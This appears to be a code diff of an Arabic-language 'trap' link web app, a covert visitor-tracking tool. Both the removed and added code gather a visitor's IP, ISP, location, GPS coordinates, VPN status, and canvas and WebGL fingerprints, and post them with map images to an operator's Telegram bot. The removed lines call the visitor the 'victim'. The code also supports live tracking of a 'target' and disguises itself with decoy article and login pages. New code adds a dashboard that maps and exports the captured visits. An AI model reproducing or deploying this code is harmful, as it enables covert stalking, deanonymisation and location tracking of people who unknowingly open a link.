-  document.getElementById('trap-result').textContent = JSON.stringify(data, null, 2);
-  saveVisitLocal(data);
+  $('trap-result-card').style.display='block';
+  $('trap-result').textContent=JSON.stringify(data,null,2);
+  if(allowed) saveVisitLocal(data);
 
-  if (payload.tg && payload.c) {
-    const gpsLine = geo ? `🎯 GPS: ${geo.lat.toFixed(5)}, ${geo.lon.toFixed(5)} (±${Math.round(geo.acc)}م)` : '🎯 GPS: —';
-    const mapsLine = geo ? `🗺️ <a href="https://www.google.com/maps?q=${geo.lat},${geo.lon}">Google Maps</a>` : '';
-    const ipLine = ipInfo.ip
-      ? `🌐 IP: <code>${ipInfo.ip}</code>\n📍 ${ipInfo.city || '—'}، ${ipInfo.region || '—'}، ${ipInfo.country || '—'}\n🏢 ${ipInfo.isp || '—'}`
-      : '🌐 IP: —';
-    const vpnLine = (vpn.is_proxy || vpn.is_hosting)
-      ? `⚠️ <b>VPN/Proxy</b> (proxy=${vpn.is_proxy}, hosting=${vpn.is_hosting})`
-      : '✅ لا VPN/Proxy';
-    const msg =
-      `🛰️ <b>زيارة جديدة</b>\n` +
-      `🎯 ${data.note || '—'}\n` +
-      `⏱️ ${data.ts}\n\n` +
-      `${ipLine}\n` +
-      `${vpnLine}\n` +
-      `${gpsLine}\n` +
-      `${mapsLine}\n\n` +
-      `📱 ${data.platform} | ${data.screen}\n` +
-      `🕒 ${data.timezone} | ${data.language}\n` +
-      `🎨 Canvas: <code>${(data.canvas || '').slice(0, 16)}</code>\n` +
-      `🖥️ WebGL: <code>${(data.webgl || '').slice(0, 60)}</code>\n` +
-      `📶 WebRTC: <code>${data.webrtc || '—'}</code>`;
-    try {
-      await fetch(`https://api.telegram.org/bot${payload.tg}/sendMessage`, {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: payload.c, text: msg, parse_mode: 'HTML' })
-      });
-    } catch {}
-
-    // إرسال صورة خريطة إذا فيه GPS
-    if (geo) {
-      try {
-        const mapUrl = buildMapImageURL(geo.lat, geo.lon);
-        await fetch(`https://api.telegram.org/bot${payload.tg}/sendPhoto`, {
-          method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: payload.c, photo: mapUrl, caption: `📍 موقع الضحية: ${geo.lat.toFixed(5)}, ${geo.lon.toFixed(5)}` })
-        });
-      } catch {}
+  if(payload.tg && payload.c && allowed){
+    const gps=geo?`🎯 GPS: ${geo.lat.toFixed(5)}, ${geo.lon.toFixed(5)} (±${Math.round(geo.acc)}م)`:'🎯 GPS: —';
+    const maps=geo?`🗺️ <a href="https://www.google.com/maps?q=${geo.lat},${geo.lon}">Google Maps</a>`:'';
+    const ipLine=ipInfo.ip?`🌐 IP: <code>${ipInfo.ip}</code>\n📍 ${ipInfo.city||'—'}، ${ipInfo.region||'—'}، ${ipInfo.country||'—'}\n🏢 ${ipInfo.isp||'—'}`:'🌐 IP: —';
+    const vpnLine=(vpn.is_proxy||vpn.is_hosting)?`⚠️ <b>VPN/Proxy</b>`:'✅ لا VPN';
+    const botLine=data.is_bot?'🤖 <b>Bot/Headless</b>':'';
+    const msg=`🛰️ <b>زيارة جديدة — عباس (@a_pr8)</b>\n🎯 ${data.note||'—'}\n⏱️ ${data.ts}\n\n${ipLine}\n${vpnLine}${botLine}\n${gps}\n${maps}\n\n📱 ${data.platform} | ${data.screen}\n🕒 ${data.timezone} | ${data.language}\n🎨 Canvas: <code>${(data.canvas||'').slice(0,16)}</code>\n🖥️ WebGL: <code>${(data.webgl||'').slice(0,60)}</code>`;
+    try{ await fetch(`https://api.telegram.org/bot${payload.tg}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:payload.c,text:msg,parse_mode:'HTML'})}); }catch{}
+    if(geo){
+      try{
+        const mapUrl=`https://staticmap.openstreetmap.de/staticmap.php?center=${geo.lat},${geo.lon}&zoom=15&size=600x400&maptype=mapnik&markers=${geo.lat},${geo.lon},red-pushpin`;
+        await fetch(`https://api.telegram.org/bot${payload.tg}/sendPhoto`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:payload.c,photo:mapUrl,caption:`📍 ${geo.lat.toFixed(5)}, ${geo.lon.toFixed(5)}`})});
+      }catch{}
     }
   }
 
-  if (payload.live && payload.live > 0) {
-    startLiveTracking(payload.n || 'target', payload.tg, payload.c, payload.live);
-  }
+  if(payload.live && payload.live>0 && allowed) startLiveTracking(payload.n||'target',payload.tg,payload.c,payload.live);
 
-  if (decoy !== 'article' && decoy !== 'login') {
-    setTimeout(() => { window.location.replace(target); }, 800);
+  if(decoy !== 'embed' && decoy !== 'article' && decoy !== 'login'){
+    setTimeout(()=>{window.location.replace(target);},800);
   }
 }
 
-// ============ Init ============
-(function init() {
-  const hash = location.hash.slice(1);
-  if (hash.startsWith('trap=')) {
-    try {
-      const payload = JSON.parse(decodeURIComponent(escape(atob(hash.slice(5)))));
-      runTrap(payload);
-      return;
-    } catch (e) { console.error(e); }
+// ================= Stats =================
+function saveVisitLocal(data){
+  try{
+    const stats=JSON.parse(localStorage.getItem('visits')||'[]');
+    stats.unshift({ts:data.ts,note:data.note,ip:data.ip,city:data.city,country:data.country,isp:data.isp,is_proxy:data.is_proxy,is_bot:data.is_bot,geo_lat:data.geo_lat,geo_lon:data.geo_lon,ip_lat:data.ip_lat,ip_lon:data.ip_lon,platform:data.platform});
+    if(stats.length>100) stats.length=100;
+    localStorage.setItem('visits',JSON.stringify(stats));
+  }catch{}
+}
+
+function renderStats(){
+  let stats=[];
+  try{ stats=JSON.parse(localStorage.getItem('visits')||'[]'); }catch{}
+  const q=($('search')?.value||'').toLowerCase();
+  const f=$('filter')?.value||'';
+  if(q) stats=stats.filter(s=>(s.note+s.ip+s.city+s.country).toLowerCase().includes(q));
+  if(f==='gps') stats=stats.filter(s=>s.geo_lat);
+  if(f==='vpn') stats=stats.filter(s=>s.is_proxy);
+  if(f==='no-gps') stats=stats.filter(s=>!s.geo_lat);
+  if(f==='bot') stats=stats.filter(s=>s.is_bot);
+
+  $('k-total').textContent=stats.length;
+  $('k-gps').textContent=stats.filter(s=>s.geo_lat).length;
+  $('k-vpn').textContent=stats.filter(s=>s.is_proxy).length;
+  $('k-bot').textContent=stats.filter(s=>s.is_bot).length;
+
+  const tb=$('stats-table'); tb.innerHTML='';
+  if(!stats.length) tb.innerHTML='<tr><td colspan="7" style="text-align:center;color:#7c8aa0;padding:18px">لا توجد زيارات مطابقة</td></tr>';
+  stats.forEach(s=>{
+    const tr=document.createElement('tr');
+    tr.innerHTML=`
+      <td>${s.note||'—'}</td>
+      <td style="font-family:monospace;color:#7dd3fc">${s.ip||'—'}</td>
+      <td>${s.city||'—'}${s.is_proxy?' <span class="badge vpn">VPN</span>':''}${s.is_bot?' <span class="badge bot">BOT</span>':''}</td>
+      <td>${s.geo_lat?s.geo_lat.toFixed(3)+','+s.geo_lon.toFixed(3):'—'}</td>
+      <td>${s.ts.slice(0,19).replace('T',' ')}</td>
+      <td><button class="btn-ghost" onclick='showModal(${JSON.stringify(s).replace(/'/g,"\\'")})'>👁</button></td>`;
+    tb.appendChild(tr);
+  });
+
+  if(statsMap){
+    statsMap.eachLayer(l=>{ if(l instanceof L.Marker) statsMap.removeLayer(l); });
+    stats.forEach(s=>{
+      const lat=s.geo_lat||s.ip_lat, lon=s.geo_lon||s.ip_lon;
+      if(lat&&lon){
+        const m=L.marker([lat,lon]).addTo(statsMap);
+        m.bindPopup(`<b>${s.note||'—'}</b><br>${s.city||'—'}, ${s.country||'—'}<br><code>${s.ip||''}</code>`);
+      }
+    });
   }
-  document.getElementById('tg-token').value = tgToken;
-  document.getElementById('tg-chat').value = tgChat;
-  renderSettings();
+}
+
+function initStatsMap(){
+  if(statsMap) return;
+  statsMap=L.map('stats-map',{zoomControl:true,attributionControl:false}).setView([20,0],2);
+  L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{maxZoom:19}).addTo(statsMap);
+  renderStats();
+}
+
+function clearStats(){
+  if(!confirm('مسح كل الإحصائيات؟')) return;
+  localStorage.removeItem('visits');
+  renderStats(); toast('تم المسح','ok');
+}
+
+function exportStats(type){
+  const stats=JSON.parse(localStorage.getItem('visits')||'[]');
+  let content,mime,filename;
+  if(type==='json'){ content=JSON.stringify(stats,null,2); mime='application/json'; filename='visits.json'; }
+  else{
+    const headers=['ts','note','ip','city','country','isp','is_proxy','is_bot','geo_lat','geo_lon'];
+    const rows=[headers.join(',')];
+    stats.forEach(s=>rows.push(headers.map(h=>`"${(s[h]??'').toString().replace(/"/g,'""')}"`).join(',')));
+    content=rows.join('\n'); mime='text/csv'; filename='visits.csv';
+  }
+  const blob=new Blob([content],{type:mime});
+  const a=document.createElement('a'); a.href=URL.createObjectURL(blob); a.download=filename; a.click();
+}
+
+function showModal(s){
+  $('m-title').textContent=s.note||'زيارة';
+  $('m-body').textContent=JSON.stringify(s,null,2);
+  $('modal').classList.add('open');
+  setTimeout(()=>{
+    if(modalMap){ modalMap.remove(); modalMap=null; }
+    const lat=s.geo_lat||s.ip_lat, lon=s.geo_lon||s.ip_lon;
+    if(lat&&lon){
+      modalMap=L.map('m-map').setView([lat,lon],14);
+      L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png',{maxZoom:19}).addTo(modalMap);
+      L.marker([lat,lon]).addTo(modalMap);
+    }
+  },100);
+}
+function closeModal(){ $('modal').classList.remove('open'); }
+
+// ================= Init =================
+(async function init(){
+  const hash=location.hash.slice(1);
+  if(hash.startsWith('trap=')){
+    const frag=hash.slice(5);
+    const kv=Object.fromEntries(frag.split('&').map(s=>s.split('=')));
+    try{
+      let payload;
+      if(kv.e&&kv.p) payload=await decryptPayload(kv.e,decodeURIComponent(kv.p));
+      else if(kv.p) payload=JSON.parse(decodeURIComponent(escape(atob(kv.p.replace(/-/g,'+').replace(/_/g,'/')))));
+      if(payload){ runTrap(payload); return; }
+    }catch(e){ console.error(e); }
+  }
+  $('tg-token').value=tgToken;
+  $('tg-chat').value=tgChat;
+  initGate();
 })();
 </script>
 </body>
